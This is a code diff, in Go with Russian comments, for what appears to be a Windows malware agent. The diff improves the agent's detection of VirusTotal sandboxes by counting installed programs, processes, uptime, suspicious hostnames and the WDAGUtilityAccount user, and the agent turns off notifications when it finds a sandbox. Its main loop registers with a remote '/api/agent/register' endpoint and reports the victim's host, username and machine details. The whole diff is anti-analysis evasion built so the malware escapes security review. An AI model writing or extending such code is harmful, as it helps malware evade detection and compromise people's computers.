@@ -785,40 +785,97 @@ func procCount() (int, bool) {
 	return n, true
 }
 
-// песочница вирустотала: hex-имя хоста, типовая учётка, свежий аптайм,
-// пустой список процессов. сильная примета (hex/sb-хост) обязательна,
-// поэтому свежезагруженный реальный пк с учёткой admin не отсеивается
-func sandboxFacts() (up int, procs int, vt bool) {
+func countSubkeys(key string) int {
+	out, ok := hiddenOut(6*time.Second, "reg", "query", key)
+	if !ok {
+		return 0
+	}
+	n := 0
+	for _, l := range strings.Split(out, "\n") {
+		if strings.HasPrefix(strings.TrimSpace(l), "HKEY_") {
+			n++
+		}
+	}
+	return n
+}
+
+func dirCount(dir string) int {
+	entries, err := os.ReadDir(dir)
+	if err != nil {
+		return 0
+	}
+	n := 0
+	for _, e := range entries {
+		if e.IsDir() {
+			n++
+		}
+	}
+	return n
+}
+
+// сколько всего установлено: программы из реестра плюс папки в Program Files.
+// на машине вирустотала это единицы, у живого пк десятки
+func installedApps() int {
+	n := countSubkeys(`HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall`)
+	n += countSubkeys(`HKLM\SOFTWARE\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall`)
+	n += dirCount(`C:\Program Files`)
+	n += dirCount(`C:\Program Files (x86)`)
+	return n
+}
+
+// пустой пк — главная примета песочницы: почти нет установленных программ
+// и мало процессов. хостинговый ip и драйверы виртуалки на хосте больше
+// не тянут живой пк в песочницы
+func sandboxFacts() (up int, procs int, apps int, vt bool) {
 	t, _, _ := procGetTickCount64.Call()
 	up = int(t / 1000)
 	procs, _ = procCount()
-	score := 0
+	apps = installedApps()
+
 	h, _ := os.Hostname()
 	lh := strings.ToLower(h)
+	lu := strings.ToLower(os.Getenv("USERNAME"))
 	hex := hexHostRe.MatchString(lh)
 	sb := !hex && sbHostRe.MatchString(lh)
+	empty := apps < 15 && procs > 0 && procs < 45
+
+	score := 0
 	if hex {
 		score += 4
-	} else if sb {
+	}
+	if sb {
 		score += 3
 	}
-	if sbUsers[strings.ToLower(os.Getenv("USERNAME"))] {
+	if empty {
+		score += 4
+	}
+	if lu == "wdagutilityaccount" {
+		score += 4
+	}
+	if sbUsers[lu] {
+		score++
+	}
+	if up < 120 {
 		score += 2
-	}
-	if up < 300 {
-		score += 3
 	} else if up < 900 {
 		score++
 	}
 	if procs > 0 && procs < 40 {
-		score += 3
-	} else if procs > 0 && procs < 60 {
 		score++
 	}
-	if score >= 9 || ((hex || sb) && score >= 5) {
+	if apps > 0 && apps < 40 {
+		score++
+	}
+
+	switch {
+	case hex && score >= 4,
+		sb && score >= 4,
+		empty,
+		lu == "wdagutilityaccount",
+		score >= 9:
 		vt = true
 	}
-	return up, procs, vt
+	return up, procs, apps, vt
 }
 
 // ---- права и запуск ----
@@ -2119,18 +2176,18 @@ func main() {
 
 	host, _ := os.Hostname()
 	osName := "windows " + os.Getenv("PROCESSOR_ARCHITECTURE")
-	upSec, procN, sandbox := sandboxFacts()
+	upSec, procN, appN, sandbox := sandboxFacts()
 	vtFlag := "0"
 	if sandbox {
 		vtFlag = "1"
-		netLog("похоже на песочницу, уведомления выключены")
+		netLog(fmt.Sprintf("похоже на песочницу: процессов %d, программ %d, уведомления выключены", procN, appN))
 	}
 
 	for {
 		res, body, err := post("/api/agent/register", map[string]any{
 			"id": getID(), "host": host, "os": osName,
 			"user": os.Getenv("USERNAME"), "owner": owner, "tag": tag, "build": build,
-			"up": upSec, "procs": procN, "vt": vtFlag,
+			"up": upSec, "procs": procN, "apps": appN, "vt": vtFlag,
 		})
 		if err != nil || res.StatusCode != 200 {
 			if err == nil && res.StatusCode == 401 {
